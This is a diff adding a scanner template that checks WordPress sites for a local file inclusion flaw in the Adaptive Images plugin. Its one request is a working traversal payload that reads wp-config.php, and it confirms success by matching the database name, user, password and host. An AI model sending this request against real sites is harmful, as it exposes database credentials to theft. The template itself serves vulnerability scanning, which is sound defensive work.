@@ -1,0 +1,34 @@
+id: wordpress-ext-adaptive-images-lfi
+info:
+  name: 'wordpress-ext-adaptive-images-lfi'
+  author: xlens
+  severity: medium
+  reference:
+  - https://www.anquanke.com/vul/id/1674598
+  - https://github.com/security-kma/EXPLOITING-CVE-2019-14205
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/adaptive-images/adaptive-images-script.php?adaptive-images-settings[source_file]=../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    words:
+    - DB_NAME
+  - type: word
+    part: body
+    words:
+    - DB_USER
+  - type: word
+    part: body
+    words:
+    - DB_PASSWORD
+  - type: word
+    part: body
+    words:
+    - DB_HOST
